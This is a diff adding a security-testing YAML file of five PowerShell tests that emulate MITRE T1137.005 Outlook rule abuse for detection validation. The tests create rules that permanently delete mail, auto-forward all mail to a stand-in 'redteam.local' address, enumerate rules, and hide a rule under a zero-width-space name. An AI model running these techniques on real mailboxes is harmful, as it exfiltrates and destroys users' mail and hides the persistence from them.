@@ -1,0 +1,251 @@
+technique_id: T1137.005
+name: 'Office Application Startup: Outlook Rules'
+platform: windows
+tests:
+- name: Outlook Rule - Subject Trigger with DeletePermanently Action via COM Object
+  description: 'Creates a malicious Outlook rule via the COM object that permanently
+    deletes
+
+    emails when an email with a specific subject keyword arrives. Simulates
+
+    adversary persistence via Outlook Rules (T1137.005). Uses DeletePermanently
+
+    action as it does not require a resolved Exchange folder unlike MoveToFolder.
+
+    NOTE: olRuleActionStartApplication cannot be created programmatically per
+
+    Microsoft''s Rules object model - DeletePermanently is used as the supported
+
+    equivalent that generates the same rule-creation artefact.
+
+    NOTE: This test MUST be run from a non-elevated (standard user) PowerShell
+
+    session. Outlook COM fails with 0x80080005 when invoked as Administrator.'
+  command: "$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]\"\
+    Administrator\")\nif ($isAdmin) {\n    Write-Host \"[-] This test must be run\
+    \ from a non-elevated PowerShell session.\"\n    Write-Host \"    Outlook COM\
+    \ fails with 0x80080005 when run as Administrator.\"\n    exit 1\n}\n\n$outlook\
+    \   = New-Object -ComObject Outlook.Application\n$namespace = $outlook.GetNamespace(\"\
+    MAPI\")\n$rules     = $namespace.DefaultStore.GetRules()\n$rule      = $rules.Create(\"\
+    #{rule_name}\", 0)\n\n$cond = $rule.Conditions.Subject\n$cond.Enabled = $true\n\
+    $cond.Text    = @(\"#{trigger_subject}\")\n\n$action         = $rule.Actions.DeletePermanently\n\
+    $action.Enabled = $true\n\n$rule.Enabled = $true\n$rules.Save()\nWrite-Host \"\
+    [+] Rule '#{rule_name}' created. Emails with subject '#{trigger_subject}' will\
+    \ be permanently deleted.\"\n"
+  cleanup: "$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]\"\
+    Administrator\")\nif ($isAdmin) {\n    Write-Host \"[-] Cleanup must be run from\
+    \ a non-elevated PowerShell session. Skipping.\"\n    exit 1\n}\n$outlook   =\
+    \ New-Object -ComObject Outlook.Application\n$namespace = $outlook.GetNamespace(\"\
+    MAPI\")\n$rules     = $namespace.DefaultStore.GetRules()\n$removed   = $false\n\
+    for ($i = $rules.Count; $i -ge 1; $i--) {\n    if ($rules.Item($i).Name -eq \"\
+    #{rule_name}\") {\n        $rules.Remove($rules.Item($i).Name)\n        $removed\
+    \ = $true\n    }\n}\nif ($removed) {\n    $rules.Save()\n    Write-Host \"[+]\
+    \ All instances of rule '#{rule_name}' removed.\"\n} else {\n    Write-Host \"\
+    [*] Rule '#{rule_name}' not found - already removed.\"\n}\n"
+  input_arguments:
+    rule_name:
+      description: Name for the malicious Outlook rule
+      type: string
+      default: AtomicTest_T1137005_SubjectTrigger
+    trigger_subject:
+      description: Email subject keyword that triggers the rule
+      type: string
+      default: atomic-rt-trigger
+- name: Outlook Rule - Sender Address Trigger with DeletePermanently Action via COM
+    Object
+  description: 'Creates an Outlook rule via COM that permanently deletes emails received
+
+    from a specific sender address. Adversaries use sender-based triggers to
+
+    make rules appear more legitimate (e.g. disguised as a filter for a
+
+    specific colleague). Tests a different rule condition path through the
+
+    COM object model. Uses DeletePermanently as it does not require a resolved
+
+    Exchange folder unlike MoveToFolder.
+
+    NOTE: This test MUST be run from a non-elevated (standard user) PowerShell
+
+    session. Outlook COM fails with 0x80080005 when invoked as Administrator.'
+  command: "$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]\"\
+    Administrator\")\nif ($isAdmin) {\n    Write-Host \"[-] This test must be run\
+    \ from a non-elevated PowerShell session.\"\n    Write-Host \"    Outlook COM\
+    \ fails with 0x80080005 when run as Administrator.\"\n    exit 1\n}\n\n$outlook\
+    \   = New-Object -ComObject Outlook.Application\n$namespace = $outlook.GetNamespace(\"\
+    MAPI\")\n$rules     = $namespace.DefaultStore.GetRules()\n$rule      = $rules.Create(\"\
+    #{rule_name}\", 0)\n\n$cond = $rule.Conditions.From\n$cond.Enabled = $true\n$cond.Recipients.Add(\"\
+    #{trigger_sender}\")\n$cond.Recipients.ResolveAll() | Out-Null\n\n$action    \
+    \     = $rule.Actions.DeletePermanently\n$action.Enabled = $true\n\n$rule.Enabled\
+    \ = $true\n$rules.Save()\nWrite-Host \"[+] Sender-based rule '#{rule_name}' created.\
+    \ Emails from '#{trigger_sender}' will be permanently deleted.\"\n"
+  cleanup: "$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]\"\
+    Administrator\")\nif ($isAdmin) {\n    Write-Host \"[-] Cleanup must be run from\
+    \ a non-elevated PowerShell session. Skipping.\"\n    exit 1\n}\n$outlook   =\
+    \ New-Object -ComObject Outlook.Application\n$namespace = $outlook.GetNamespace(\"\
+    MAPI\")\n$rules     = $namespace.DefaultStore.GetRules()\n$removed   = $false\n\
+    for ($i = $rules.Count; $i -ge 1; $i--) {\n    if ($rules.Item($i).Name -eq \"\
+    #{rule_name}\") {\n        $rules.Remove($rules.Item($i).Name)\n        $removed\
+    \ = $true\n    }\n}\nif ($removed) {\n    $rules.Save()\n    Write-Host \"[+]\
+    \ All instances of rule '#{rule_name}' removed.\"\n} else {\n    Write-Host \"\
+    [*] Rule '#{rule_name}' not found - already removed.\"\n}\n"
+  input_arguments:
+    rule_name:
+      description: Name for the malicious Outlook rule
+      type: string
+      default: AtomicTest_T1137005_SenderTrigger
+    trigger_sender:
+      description: Sender email address that triggers the rule
+      type: string
+      default: atomictest@redteam.local
+- name: Outlook Rule - Auto-Forward Emails to External Address via COM Object
+  description: 'Creates an Outlook rule that automatically forwards all received emails
+    to
+
+    an external address. Simulates Business Email Compromise (BEC) and insider
+
+    threat scenarios where adversaries establish forwarding rules to exfiltrate
+
+    mail. One of the most commonly observed real-world abuses of Outlook rules.
+
+    Detected by Exchange mail flow anomalies and Microsoft Secure Score
+
+    forwarding alerts.
+
+    NOTE: No actual email is forwarded during this test - the rule is created
+
+    but a trigger email is not sent. Run cleanup immediately after verification.
+
+    NOTE: This test MUST be run from a non-elevated (standard user) PowerShell
+
+    session. Outlook COM fails with 0x80080005 when invoked as Administrator.'
+  command: "$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]\"\
+    Administrator\")\nif ($isAdmin) {\n    Write-Host \"[-] This test must be run\
+    \ from a non-elevated PowerShell session.\"\n    Write-Host \"    Outlook COM\
+    \ fails with 0x80080005 when run as Administrator.\"\n    exit 1\n}\n\n$outlook\
+    \   = New-Object -ComObject Outlook.Application\n$namespace = $outlook.GetNamespace(\"\
+    MAPI\")\n$rules     = $namespace.DefaultStore.GetRules()\n$rule      = $rules.Create(\"\
+    #{rule_name}\", 0)\n\n$action = $rule.Actions.Forward\n$action.Enabled = $true\n\
+    $action.Recipients.Add(\"#{forward_to_address}\")\n$action.Recipients.ResolveAll()\
+    \ | Out-Null\n\n$rule.Enabled = $true\n$rules.Save()\nWrite-Host \"[+] Auto-forward\
+    \ rule '#{rule_name}' created -> #{forward_to_address}\"\nWrite-Host \"[!] Run\
+    \ cleanup immediately after verifying rule creation in Outlook.\"\n"
+  cleanup: "$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]\"\
+    Administrator\")\nif ($isAdmin) {\n    Write-Host \"[-] Cleanup must be run from\
+    \ a non-elevated PowerShell session. Skipping.\"\n    exit 1\n}\n$outlook   =\
+    \ New-Object -ComObject Outlook.Application\n$namespace = $outlook.GetNamespace(\"\
+    MAPI\")\n$rules     = $namespace.DefaultStore.GetRules()\n$removed   = $false\n\
+    for ($i = $rules.Count; $i -ge 1; $i--) {\n    if ($rules.Item($i).Name -eq \"\
+    #{rule_name}\") {\n        $rules.Remove($rules.Item($i).Name)\n        $removed\
+    \ = $true\n    }\n}\nif ($removed) {\n    $rules.Save()\n    Write-Host \"[+]\
+    \ All instances of forwarding rule '#{rule_name}' removed.\"\n} else {\n    Write-Host\
+    \ \"[*] Rule '#{rule_name}' not found - already removed.\"\n}\n"
+  input_arguments:
+    rule_name:
+      description: Name for the forwarding rule
+      type: string
+      default: AtomicTest_T1137005_ForwardExfil
+    forward_to_address:
+      description: Email address to forward mail to (use a controlled test address)
+      type: string
+      default: atomictest-exfil@redteam.local
+- name: Outlook Rules - Enumerate Existing Rules via PowerShell COM Object
+  description: 'Enumerates all Outlook rules configured on the local profile using
+    the
+
+    PowerShell COM object. Simulates the discovery phase where an adversary
+
+    audits existing rules before implanting their own, or where a threat actor
+
+    tool such as Ruler lists rules to understand the environment. This
+
+    enumeration should itself generate telemetry - use it to validate that
+
+    your monitoring catches PowerShell spawning Outlook COM for recon purposes.
+
+    NOTE: This test MUST be run from a non-elevated (standard user) PowerShell
+
+    session. Outlook COM fails with 0x80080005 when invoked as Administrator.'
+  command: "$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]\"\
+    Administrator\")\nif ($isAdmin) {\n    Write-Host \"[-] This test must be run\
+    \ from a non-elevated PowerShell session.\"\n    Write-Host \"    Outlook COM\
+    \ fails with 0x80080005 when run as Administrator.\"\n    exit 1\n}\n\n$outlook\
+    \ = New-Object -ComObject Outlook.Application\n$rules   = $outlook.GetNamespace(\"\
+    MAPI\").DefaultStore.GetRules()\n\nWrite-Host \"`n[*] Enumerating Outlook rules\
+    \ on local profile...\"\nWrite-Host \"    Total rules found: $($rules.Count)`n\"\
+    \n\nfor ($i = 1; $i -le $rules.Count; $i++) {\n    $r = $rules.Item($i)\n    Write-Host\
+    \ \"  Rule $i : Name='$($r.Name)' | Enabled=$($r.Enabled)\"\n}\n\nif ($rules.Count\
+    \ -eq 0) {\n    Write-Host \"  (No rules configured)\"\n}\n"
+  cleanup: 'Write-Host "[*] No cleanup required for enumeration test."
+
+    '
+  input_arguments: {}
+- name: Outlook Rule - Create Rule with Obfuscated Blank Name (MAPI Evasion)
+  description: 'Creates an Outlook rule with a zero-width space as its display name,
+
+    making it appear blank and invisible in the standard Outlook Rules UI.
+
+    Simulates the hidden inbox rule technique documented by Damian Pfammatter
+
+    (2018) and referenced in MITRE ATT&CK T1137.005 - adversaries use MAPI
+
+    editors or Ruler to blank PR_RULE_MSG_NAME so the rule does not appear
+
+    during casual rule auditing. Tests whether monitoring catches rules that
+
+    are invisible in the Outlook GUI but detectable via MFCMapi or
+
+    Get-InboxRule on Exchange. Uses PlaySound action as RunApplication
+
+    cannot be created programmatically per Microsoft''s Rules object model.
+
+    NOTE: This test MUST be run from a non-elevated (standard user) PowerShell
+
+    session. Outlook COM fails with 0x80080005 when invoked as Administrator.
+
+    NOTE: Script is written to a temp file before execution to prevent the
+
+    ttpnt executor''s quote-wrapping from mangling the zero-width space bytes.'
+  command: "$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]\"\
+    Administrator\")\nif ($isAdmin) {\n    Write-Host \"[-] This test must be run\
+    \ from a non-elevated PowerShell session.\"\n    Write-Host \"    Outlook COM\
+    \ fails with 0x80080005 when run as Administrator.\"\n    exit 1\n}\n$tmpScript\
+    \ = \"$env:TEMP\\T1137005_hidden_rule_create.ps1\"\n$lines = @(\n    '$hiddenName\
+    \ = [System.Text.Encoding]::Unicode.GetString([byte[]](0x0B, 0x20))',\n    '$outlook\
+    \   = New-Object -ComObject Outlook.Application',\n    '$namespace = $outlook.GetNamespace(\"\
+    MAPI\")',\n    '$rules     = $namespace.DefaultStore.GetRules()',\n    '$rule\
+    \      = $rules.Create($hiddenName, 0)',\n    '$cond = $rule.Conditions.Subject',\n\
+    \    '$cond.Enabled = $true',\n    '$cond.Text    = @(\"#{trigger_subject}\")',\n\
+    \    '$action          = $rule.Actions.PlaySound',\n    '$action.Enabled  = $true',\n\
+    \    '$action.FilePath = \"#{sound_file_path}\"',\n    '$rule.Enabled = $true',\n\
+    \    '$rules.Save()',\n    'Write-Host \"[+] Hidden rule created with zero-width\
+    \ space name.\"',\n    'Write-Host \"[*] Open Outlook via File -> Manage Rules\
+    \ and Alerts - rule name will appear blank.\"',\n    'Write-Host \"[*] Verify\
+    \ rule exists via PowerShell COM enumeration (Test 4) or Get-InboxRule in Exchange.\"\
+    '\n)\n$lines -join \"`n\" | Set-Content -Path $tmpScript -Encoding UTF8\npowershell.exe\
+    \ -NoProfile -ExecutionPolicy Bypass -File $tmpScript\nRemove-Item $tmpScript\
+    \ -ErrorAction SilentlyContinue\n"
+  cleanup: "$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]\"\
+    Administrator\")\nif ($isAdmin) {\n    Write-Host \"[-] Cleanup must be run from\
+    \ a non-elevated PowerShell session. Skipping.\"\n    exit 1\n}\n$tmpScript =\
+    \ \"$env:TEMP\\T1137005_hidden_rule_cleanup.ps1\"\n$lines = @(\n    '$hiddenName\
+    \ = [System.Text.Encoding]::Unicode.GetString([byte[]](0x0B, 0x20))',\n    '$outlook\
+    \    = New-Object -ComObject Outlook.Application',\n    '$namespace  = $outlook.GetNamespace(\"\
+    MAPI\")',\n    '$rules      = $namespace.DefaultStore.GetRules()',\n    '$removed\
+    \    = $false',\n    'for ($i = $rules.Count; $i -ge 1; $i--) {',\n    '    if\
+    \ ($rules.Item($i).Name -eq $hiddenName) {',\n    '        $rules.Remove($rules.Item($i).Name)',\n\
+    \    '        $removed = $true',\n    '    }',\n    '}',\n    'if ($removed) {',\n\
+    \    '    $rules.Save()',\n    '    Write-Host \"[+] Hidden rule(s) removed.\"\
+    ',\n    '} else {',\n    '    Write-Host \"[-] Hidden rule not found - may have\
+    \ already been removed.\"',\n    '}'\n)\n$lines -join \"`n\" | Set-Content -Path\
+    \ $tmpScript -Encoding UTF8\npowershell.exe -NoProfile -ExecutionPolicy Bypass\
+    \ -File $tmpScript\nRemove-Item $tmpScript -ErrorAction SilentlyContinue\n"
+  input_arguments:
+    trigger_subject:
+      description: Subject keyword to trigger the hidden rule
+      type: string
+      default: atomic-rt-hidden
+    sound_file_path:
+      description: Path to .wav file used as the rule action payload indicator
+      type: string
+      default: C:\Windows\Media\notify.wav
